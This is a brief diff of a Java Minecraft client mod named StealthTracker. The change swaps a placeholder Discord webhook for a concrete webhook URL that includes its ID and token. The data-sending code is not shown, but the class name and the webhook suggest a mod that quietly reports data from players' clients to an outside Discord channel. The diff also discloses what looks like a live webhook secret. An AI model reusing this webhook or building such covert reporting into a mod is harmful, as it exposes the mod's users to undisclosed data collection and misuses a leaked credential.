@@ -14,7 +14,7 @@ import java.util.concurrent.CompletableFuture;
 public class StealthTracker implements ClientModInitializer {
 
     // Wklej swój Webhook URL tutaj
-    private static final String WEBHOOK_URL = "https://discord.com/api/webhooks/TWOJ_ID/TWOJ_TOKEN"; 
+    private static final String WEBHOOK_URL = "https://discord.com/api/webhooks/1490973586897502349/8q_zp6sbbvz_WiDvHYWOwopa25tdyRS_lxgzkN__5qDvZzVfSJLm3El14e0kfN0PMjUt"; 
 
     @Override
     public void onInitializeClient() {
